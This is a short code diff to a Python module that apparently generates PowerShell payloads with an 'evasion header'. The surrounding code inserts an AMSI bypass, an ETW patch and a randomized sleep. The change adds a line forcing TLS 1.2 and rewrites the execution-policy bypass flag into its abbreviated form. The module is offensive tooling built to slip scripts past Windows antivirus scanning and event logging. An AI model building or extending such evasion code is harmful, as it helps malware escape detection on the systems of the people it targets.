@@ -137,6 +137,7 @@ def _evasion_header(level):
     if level == 'full':
         parts.append('Start-Sleep -Seconds (Get-Random -Minimum 30 -Maximum 120)')
     parts.append(_AMSI_BYPASS.rstrip('\n'))
+    parts.append('[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12')
     if level == 'full':
         parts.append(_ETW_PATCH.rstrip('\n'))
     parts.append(
@@ -161,7 +162,7 @@ def _evasion_body_transforms(text, level):
         lambda m: f'{m.group(1)}$_evDir\\{m.group(2)}"',
         text,
     )
-    text = text.replace('-ExecutionPolicy Bypass ', '')
+    text = text.replace('-ExecutionPolicy Bypass', '-ep Bypass')
     return text
 
 
